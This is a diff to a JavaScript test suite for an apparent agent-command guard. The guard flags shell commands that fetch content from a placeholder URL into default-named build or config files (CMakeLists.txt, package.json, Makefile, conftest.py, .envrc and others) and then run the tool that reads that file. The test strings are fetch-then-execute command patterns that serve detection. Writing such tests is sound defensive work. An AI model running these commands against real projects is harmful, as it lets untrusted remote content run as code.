@@ -14,7 +14,7 @@ import fs from 'node:fs';
 import path from 'node:path';
 import {toolDecision} from '../src/edit-context.mjs';
 import {kindsOf} from '../src/write-guidance.mjs';
-import {copyDestinations,destinationHit,frameDataNames} from '../src/external-change-guard.mjs';
+import {copyDestinations,destinationHit,dataNames,defaultReaders,DEFAULT_READ_FILES} from '../src/external-change-guard.mjs';
 
 const fixture=t=>{
  const dir=tempDir('asc-exec-paths-');t.after(()=>fs.rmSync(dir,{recursive:true,force:true}));
@@ -520,12 +520,12 @@ test('#2674: a frame whose output goes to the null device, or a file read only a
   `{ gh issue view 1 --json body -q .body; git log -1; node -e 1; } > p.md; wc -c p.md`,`{ curl -s ${U}; cat log.md; } > log.md`,`{ curl -s ${U} -o /dev/null; make; } > out.txt`,`{ make; date; } > build.log`])
   assert.equal(decide(c,dir),null,c);
 });
-// #2674 (the coordinator's decision D): a file that a build, package or task tool reads by its default name is not data by
-// its name, even with a data extension (CMakeLists.txt, pom.xml, tsconfig.json): the commands after the fetch in the frame
-// ask as for any other file. The names come from one table (DEFAULT_READ_FILES). The review files of the corpus (a .md, a .txt) still pass.
-test('#2674 (D): a fetch into a default-named build or config file of a frame, then its tool, asks',t=>{
- const dir=fixture(t),U='https://example.invalid/x';
- for(const [run,file] of [['cmake .','CMakeLists.txt'],['cmake -S . -B b','cmakelists.txt'],['ant','build.xml'],['mvn package','pom.xml'],
+// #2674 (the coordinator's decision D, and on PR #2749 a name and its program as a pair): a fetch in a frame that writes
+// a file a program reads by its default name (DEFAULT_READ_FILES), then that program (cmake after CMakeLists.txt, also
+// behind npx, pnpm exec, mise exec or by a path), asks. Any other command after it, one not related or one not known,
+// passes as on main where the name is data by its extension. Not read (a limit): a program that runs the tool itself (npm
+// test running tsc) and a name not in the table. The review files of the corpus (a .md, a .txt) still pass.
+const D_PAIRS=[['cmake .','CMakeLists.txt'],['cmake -S . -B b','cmakelists.txt'],['ant','build.xml'],['mvn package','pom.xml'],
   ['npm ci','package-lock.json'],['npm ci','npm-shrinkwrap.json'],['npm test','package.json'],['tsc','tsconfig.json'],['npx tsc -p .','tsconfig.json'],
   ['pytest','conftest.py'],['pytest','pyproject.toml'],['direnv allow','.envrc'],['cargo build','Cargo.toml'],['make','Makefile'],['make','GNUmakefile'],
   ['composer install','composer.json'],['deno task build','deno.json'],['docker compose up','compose.yaml'],['docker compose up','docker-compose.yml'],
@@ -538,19 +538,35 @@ test('#2674 (D): a fetch into a default-named build or config file of a frame, t
   ['conda env create','environment.yml'],['gcloud app deploy','app.yaml'],['kubectl apply -k .','kustomization.yaml'],
   // CodeRabbit (PR #2749): the JSON and the name without a dot of the same tools
   ['lefthook run pre-commit','lefthook.json'],['lefthook run pre-commit','.lefthook.json'],['goreleaser release','goreleaser.yml'],['goreleaser release','goreleaser.yaml'],
-  ['serverless deploy','serverless.json'],['vercel build','now.json']])
+  ['serverless deploy','serverless.json'],['vercel build','now.json'],
+  // a rule of each program of the table
+  ['gmake','Makefile'],['yarn install','.yarnrc.yml'],['bun install','package.json'],['lerna run build','lerna.json'],['turbo run build','turbo.json'],
+  ['rush build','rush.json'],['pip install .','pyproject.toml'],['dart pub get','pubspec.yaml'],['husky','.huskyrc.json'],['npx semantic-release','.releaserc.json'],
+  ['eslint .','.eslintrc.json'],['babel src','babel.config.json'],['prettier --check .','.prettierrc.json'],['mocha','.mocharc.json'],['jest','jest.config.json'],
+  // the program behind a launcher or by a path
+  ['pnpm exec tsc','tsconfig.json'],['mise exec -- cmake .','CMakeLists.txt'],['/usr/bin/cmake .','CMakeLists.txt']];
+test('#2674 (D): a fetch into a default-named file of a frame asks before its own program only',t=>{
+ const dir=fixture(t),U='https://example.invalid/x';
+ const prog=run=>path.basename(run.replace(/^(?:npx|pnpm exec|mise exec --) /,'').split(' ')[0]);
+ assert.deepEqual(Object.keys(DEFAULT_READ_FILES).filter(p=>!D_PAIRS.some(([run])=>prog(run)===p)),[],'every program of the table has a pair');
+ for(const [run,file] of D_PAIRS){
+  assert.ok(defaultReaders(path.basename(file)).includes(prog(run)),`${run} reads ${file}`);
   for(const c of [`{ curl -s ${U}; ${run}; } > ${file}`,`( curl -s ${U}; ${run} ) > ${file}`]){
    const d=decide(c,dir);
    assert.equal(d?.decision,'ask',c);assert.ok(kinds(d).includes('external.ask'),`${c}: ${kinds(d)}`);
   }
+  // not related (date, jq) and not known (mytool): as on main, they pass where the name is data by its extension
+  if(dataNames(new Set([file])))for(const other of ['date','jq . a.json','mytool --x','npm test'].filter(o=>!defaultReaders(path.basename(file)).includes(prog(o))))
+   for(const c of [`{ curl -s ${U}; ${other}; } > ${file}`,`( curl -s ${U}; ${other} ) > ${file}`])assert.equal(decide(c,dir),null,c);
+ }
  for(const c of [`{ gh issue view 1 --json body -q .body; git log -1; node -e 1; } > review.md; wc -c review.md`,
-  `{ gh pr view 1 --json body -q .body; git diff --stat; } > review.txt; cat review.txt`,`{ curl -s ${U}; date; } > notes.txt`,`{ curl -s ${U}; cat log.md; } > log.md`])
+  `{ gh pr view 1 --json body -q .body; git diff --stat; } > review.txt; cat review.txt`,`{ curl -s ${U}; date; } > notes.txt`,`{ curl -s ${U}; cat log.md; } > log.md`,
+  `{ curl -s ${U}; mytool; } > app.yaml`,`{ curl -s ${U}; make; } > CMakeLists.txt`,`{ curl -s ${U}; tsc; } > CMakeLists.txt`])
   assert.equal(decide(c,dir),null,c);
- // review 001 Q1 (measured after re-check 2): only the output of a frame reads a default-named file as not data
- // (frameDataNames). Code read as data that parses such a file still passes, as on main; package.json still asks there.
- for(const k of ['tsconfig.json','TSCONFIG.JSON','tsconfig.base.json','compose.override.yaml','CMakeLists.txt','package.json'])assert.equal(frameDataNames(new Set([k])),false,k);
- for(const k of ['data.json','review.md','notes.txt','config.yaml','report.xml'])assert.equal(frameDataNames(new Set([k])),true,k);
- assert.equal(frameDataNames(new Set(['review.md','pom.xml'])),false);
+ // names: without case, and the families of names
+ for(const [k,p] of [['TSCONFIG.JSON','tsc'],['tsconfig.base.json','tsc'],['compose.override.yaml','docker'],['cmakelists.txt','cmake']])assert.ok(defaultReaders(k).includes(p),k);
+ for(const k of ['data.json','review.md','notes.txt','config.yaml','report.xml'])assert.deepEqual(defaultReaders(k),[],k);
+ // review 001 Q1: code read as data that parses such a file still passes, as on main; package.json still asks there
  for(const f of ['tsconfig.json','project.json','app.yaml','CMakeLists.txt'])
   assert.equal(decide(`gh pr view 1 --json files > ${f} && python3 -c "import json;print(len(json.load(open('${f}'))['files']))"`,dir),null,f);
  assert.equal(decide(`gh pr view 1 --json files > package.json && python3 -c "import json;print(len(json.load(open('package.json'))['files']))"`,dir)?.decision,'ask');
